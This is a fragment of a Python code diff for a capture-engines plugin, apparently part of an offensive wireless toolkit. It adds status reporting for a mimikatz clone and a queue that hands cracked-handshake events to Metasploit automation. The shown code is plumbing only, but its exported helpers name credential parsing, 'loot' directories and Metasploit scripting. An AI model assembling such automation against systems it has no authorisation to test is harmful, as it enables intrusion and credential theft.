+                binary = str(mim_view.get("binary") or "")
+                explicit = str(mim_cfg.get("bin") or "").strip()
+                if binary and clone_info.get("found") and _same_path(binary, clone_info.get("exe")):
+                    mim_view["binary_source"] = "clone"
+                elif binary and explicit and _same_path(binary, explicit):
+                    mim_view["binary_source"] = "config"
+                elif binary:
+                    mim_view["binary_source"] = "path"
+                else:
+                    mim_view["binary_source"] = "standin"
+                if clone_info.get("found"):
+                    mim_view["clone"] = clone_info
             return {
                 "summary": summary,
                 "engines": engines,
                 "run_dir": str(self.run_dir),
                 "iface": self.iface,
-                "cracks": self.cracks(limit=8),
+                "cracks": cracks,
+                "metasploit_queue": queue,
+                "metasploit_queue_file": str(self.paths["handshakes"] / METASPLOIT_QUEUE_FILE),
+                "mimikatz_clone": clone_info,
                 "self_heal": dict(self._heal_report),
                 "self_heal_pending": heal_pending,
             }
@@ -1616,7 +2902,7 @@ def plugin_tool_rows(shared_state: dict | None) -> list[dict]:
 
 
 def build_tools_snapshot(shared_state: dict | None = None, capture_state: dict | None = None) -> dict:
-    """Unified tools view: 13 engines + every plugin, each with state/reason/fix."""
+    """Unified tools view: 15 engines + every plugin, each with state/reason/fix."""
     shared = shared_state if isinstance(shared_state, dict) else {}
     capture = capture_state if isinstance(capture_state, dict) else shared.get("capture_engines")
     if not isinstance(capture, dict):
@@ -1642,6 +2928,32 @@ def build_tools_snapshot(shared_state: dict | None = None, capture_state: dict |
                 "detail": _shorten(engine.get("last_result") or engine.get("last_error") or ""),
                 "install": engine.get("install", ""),
             })
+            if isinstance(engine.get("clone"), dict):
+                items[-1]["clone"] = dict(engine["clone"])
+    clone = capture.get("mimikatz_clone")
+    if not (isinstance(clone, dict) and clone.get("found")) and isinstance(engines, dict):
+        mim_engine = engines.get("mimikatz")
+        if isinstance(mim_engine, dict) and isinstance(mim_engine.get("clone"), dict):
+            clone = mim_engine.get("clone")
+    if isinstance(clone, dict) and clone.get("found"):
+        launchable = bool(clone.get("launchable"))
+        clone_line = mimikatz_clone_line(clone)
+        items.append({
+            "id": "mimikatz:clone",
+            "name": "mimikatz clone",
+            "kind": "engine",
+            "category": "native",
+            "mode": "periodic",
+            "status": "ok" if launchable else "degraded",
+            "state": "RUN" if launchable else "FB",
+            "state_short": "RUN" if launchable else "FB",
+            "reason": _shorten(clone_line),
+            "fix": _shorten(mimikatz_clone_fix(clone)),
+            "fix_command": "" if launchable else _shorten(mimikatz_clone_fix(clone)),
+            "detail": _shorten(clone_line),
+            "install": "",
+            "clone": dict(clone),
+        })
     plugin_rows = plugin_tool_rows(shared)
     items.extend(plugin_rows)
     by_name = {row["name"]: row for row in plugin_rows}
@@ -1731,6 +3043,9 @@ class CaptureEnginesPlugin(Plugin):
         if isinstance(shared_state, dict) and self._cached_state is not None:
             try:
                 shared_state["capture_engines"] = self._cached_state
+                shared_state["metasploit_queue"] = list(
+                    self._cached_state.get("metasploit_queue") or []
+                )
                 shared_state["tools"] = build_tools_snapshot(shared_state, self._cached_state)
             except Exception:
                 logger.debug("Publishing capture tools state failed", exc_info=True)
@@ -1770,6 +3085,11 @@ class CaptureEnginesPlugin(Plugin):
         if isinstance(self._shared_state, dict):
             try:
                 self._shared_state["capture_engines"] = snapshot
+                # Stable hand-off for the msf automation consumer: structured
+                # crack/handshake events, no import from that module needed.
+                self._shared_state["metasploit_queue"] = list(
+                    snapshot.get("metasploit_queue") or []
+                )
                 self._shared_state["tools"] = build_tools_snapshot(self._shared_state, snapshot)
             except Exception:
                 logger.debug("Publishing capture state failed", exc_info=True)
@@ -1805,12 +3125,36 @@ Plugin = CaptureEnginesPlugin  # type: ignore[misc]
 
 __all__ = [
     "ENGINES",
+    "METASPLOIT_QUEUE_FILE",
+    "METASPLOIT_QUEUE_LIMIT",
+    "METASPLOIT_SLEEP_DEFAULT",
+    "METASPLOIT_SLEEP_MAX",
+    "OMNIBUS_WRAPPER_ENV_CLEAR",
     "CaptureEngineSupervisor",
     "CaptureEnginesPlugin",
     "EngineSpec",
+    "bettercap_pcap_path",
+    "build_mimikatz",
     "build_tools_snapshot",
+    "build_wifite2",
+    "collect_metasploit_events",
+    "metasploit_script",
+    "find_mimikatz_clone",
+    "mimikatz_clone_binary",
+    "mimikatz_clone_exe",
+    "mimikatz_clone_fix",
+    "mimikatz_clone_info",
+    "mimikatz_clone_line",
+    "mimikatz_clone_roots",
+    "mimikatz_loot_dir",
+    "mimikatz_loot_items",
+    "mimikatz_wine",
+    "omnibus_wrapper_command",
+    "parse_mimikatz_credentials",
     "parse_potfile_line",
     "parse_potfiles",
     "plugin_tool_rows",
     "resolve_paths",
+    "spawn_command",
+    "spawn_env",
 ]
